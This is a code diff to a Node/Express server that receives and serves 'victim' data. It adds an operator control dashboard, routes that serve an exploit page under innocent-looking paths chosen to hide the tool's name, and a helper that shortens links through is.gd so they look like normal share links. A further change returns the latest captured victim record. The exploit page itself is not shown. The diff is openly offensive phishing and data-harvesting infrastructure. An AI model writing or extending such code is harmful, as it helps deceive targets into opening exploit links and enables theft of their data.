@@ -102,7 +102,22 @@ app.post('/api/victim/data', (req, res) => {
 
 app.get('/api/victim/data/:victimId/:type', (req, res) => {
   const file = `data/victim_${req.params.victimId}_${req.params.type}.json`;
-  res.json(fs.existsSync(file) ? JSON.parse(fs.readFileSync(file, 'utf8')) : []);
+  const all = fs.existsSync(file) ? JSON.parse(fs.readFileSync(file, 'utf8')) : [];
+  res.json(req.query.last === '1' ? (all.length ? [all[all.length - 1]] : []) : all);
+});
+
+// Combined sender + live dashboard (ONE link)
+app.get('/control', (req, res) => res.sendFile(path.join(__dirname, 'public', 'control.html')));
+app.get('/control/:id', (req, res) => res.sendFile(path.join(__dirname, 'public', 'control.html')));
+// Innocent-looking victim links (no "omnihack" / "game" in the path)
+app.get('/funny/:id', (req, res) => res.sendFile(path.join(__dirname, 'public', 'exploit.html')));
+app.get('/v/:id', (req, res) => res.sendFile(path.join(__dirname, 'public', 'exploit.html')));
+// Short-link maker (is.gd) so the sent link looks like a normal share link
+app.post('/api/shorten', (req, res) => {
+  const url = req.body.url, name = (req.body.name || 'funny' + Math.random().toString(36).slice(2, 7)).replace(/[^a-zA-Z0-9]/g, '');
+  require('https').get(`https://is.gd/create.php?format=simple&url=${encodeURIComponent(url)}&shorturl=${name}`, r => {
+    let d = ''; r.on('data', c => d += c); r.on('end', () => res.json({ short: d.trim() }));
+  }).on('error', () => res.json({ short: url }));
 });
 
 app.get('/ping', (req, res) => res.json({ ok: true }));
